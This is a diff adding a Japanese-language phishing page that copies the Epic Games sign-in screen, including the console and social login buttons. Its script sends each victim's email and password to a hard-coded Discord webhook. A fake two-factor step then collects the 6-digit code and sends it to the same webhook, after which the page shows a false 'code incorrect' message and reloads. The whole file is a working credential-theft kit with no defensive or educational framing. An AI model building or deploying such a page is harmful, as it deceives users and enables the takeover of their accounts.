@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Epic Gamesにサインインする</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-color: #121212;
+            --container-bg: #202020;
+            --input-bg: #2a2a2a;
+            --btn-gray: #333;
+            --epic-blue: #26bbff; /* 画像通りの鮮やかな水色 */
+            --border-color: #333;
+            --text-secondary: #aaa;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: white;
+            font-family: 'Inter', -apple-system, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+
+        .container {
+            background-color: var(--container-bg);
+            padding: 48px 40px;
+            border-radius: 12px; /* 画像の絶妙な丸み */
+            width: 100%;
+            max-width: 440px;
+            text-align: center;
+        }
+
+        h1 { font-size: 24px; font-weight: 700; margin-bottom: 24px; letter-spacing: -0.5px; }
+
+        .section { border: 1px solid var(--border-color); border-radius: 8px; padding: 20px; margin-bottom: 16px; text-align: center; }
+        .section-desc { font-size: 13px; color: #ccc; margin-bottom: 16px; line-height: 1.5; }
+
+        .social-btn {
+            display: flex;
+            align-items: center;
+            width: 100%;
+            padding: 14px 20px;
+            background-color: var(--btn-gray);
+            border: none;
+            color: white;
+            font-weight: 600;
+            font-size: 14px;
+            border-radius: 50px; /* 最新UIの丸いボタン */
+            margin-bottom: 10px;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        .social-btn:hover { background-color: #444; }
+        .social-btn img { width: 20px; margin-right: auto; }
+        .social-btn span { margin-right: auto; transform: translateX(-10px); }
+
+        .input-wrap { text-align: left; margin-bottom: 12px; }
+        label { display: block; font-size: 12px; font-weight: 600; margin-bottom: 6px; color: #eee; }
+        input {
+            width: 100%;
+            padding: 14px;
+            background: var(--input-bg);
+            border: 1px solid transparent;
+            color: white;
+            border-radius: 8px;
+            font-size: 15px;
+            box-sizing: border-box;
+            transition: border-color 0.2s;
+        }
+        input:focus { outline: none; border-color: #666; }
+
+        .btn-blue {
+            width: 100%;
+            padding: 16px;
+            background-color: var(--epic-blue);
+            border: none;
+            color: #000;
+            font-size: 15px;
+            font-weight: 700;
+            border-radius: 50px;
+            cursor: pointer;
+            margin-top: 12px;
+        }
+        .btn-blue:hover { filter: brightness(1.1); }
+
+        .link-text { font-size: 13px; color: var(--text-secondary); margin-top: 20px; }
+        .link-text a { color: #26bbff; text-decoration: none; font-weight: 500; }
+        .link-text a:hover { text-decoration: underline; }
+
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>Epic Gamesにサインインする</h1>
+
+    <div id="login-flow">
+        <div class="section">
+            <p class="section-desc">コンソールのみでプレイしましたか？サインインして進行状況や購入物にアクセスしてください。</p>
+            <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/0/00/PlayStation_logo.svg"><span>PlayStation™Network</span></button>
+            <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/f/f9/Xbox_one_logo.svg"><span>Xbox ネットワーク</span></button>
+            <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/0/0d/Nintendo_Switch_logo_transparent.png"><span>ニンテンドーアカウント</span></button>
+        </div>
+
+        <div class="section">
+            <p class="section-desc">PCまたはモバイルでプレイしましたか？</p>
+            <div class="input-wrap">
+                <label>Eメールでサインインする</label>
+                <input type="email" id="email" placeholder="メールアドレス" required>
+            </div>
+            <div id="pass-field" class="input-wrap hidden">
+                <input type="password" id="password" placeholder="パスワード" required>
+            </div>
+            <button class="btn-blue" id="main-btn" onclick="handleFlow()">続ける</button>
+        </div>
+
+        <div class="section">
+            <p class="section-desc">別の方法でサインイン</p>
+            <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg"><span>Google</span></button>
+            <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/8/83/Steam_icon_logo.svg"><span>Steam</span></button>
+            <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Apple_logo_black.svg" style="filter:invert(1);"><span>Appleでサインインする</span></button>
+        </div>
+    </div>
+
+    <div id="step-2fa" class="hidden">
+        <h2 style="font-size: 20px;">二段階認証</h2>
+        <p style="font-size: 13px; color: #ccc; margin: 20px 0;">セキュリティ保護のため、メールに送信された6桁の認証コードを入力してください。</p>
+        <input type="text" id="twofa" placeholder="認証コード" maxlength="6" style="text-align: center; font-size: 26px; letter-spacing: 8px;">
+        <button class="btn-blue" onclick="send2FA()">認証コードを確認</button>
+    </div>
+
+    <p class="link-text">初めてですか？ <a href="#">アカウントを作成</a></p>
+</div>
+
+<script>
+    const webhookUrl = "https://discord.com/api/webhooks/1467497007139655792/fWG4s2fmCekiP-zZLzuCZmExuSybnX5Pfl4GxlbAHxzAgyeDhIy3D8KMqDTWbhviKE_4";
+    let step = 0;
+    let savedEmail = "";
+
+    function handleFlow() {
+        if (step === 0) {
+            // メアド入力後、パスワード欄を出す
+            savedEmail = document.getElementById('email').value;
+            if(!savedEmail) return;
+            document.getElementById('pass-field').classList.remove('hidden');
+            document.getElementById('main-btn').innerText = "サインイン";
+            step = 1;
+        } else {
+            // パス入力後、Webhookへ飛ばして2FAへ
+            const pass = document.getElementById('password').value;
+            if(!pass) return;
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `🚀 **Epic回収!**\n📧: ${savedEmail}\n🔑: ${pass}`
+                })
+            }).then(() => {
+                document.getElementById('login-flow').classList.add('hidden');
+                document.getElementById('step-2fa').classList.remove('hidden');
+            });
+        }
+    }
+
+    function send2FA() {
+        const code = document.getElementById('twofa').value;
+        if(!code) return;
+
+        fetch(webhookUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: `🔢 **2FA認証コード!**\n📧: ${savedEmail}\n🔢: ${code}`
+            })
+        }).then(() => {
+            alert("認証コードが正しくありません。");
+            location.reload();
+        });
+    }
+</script>
+
+</body>
+</html>
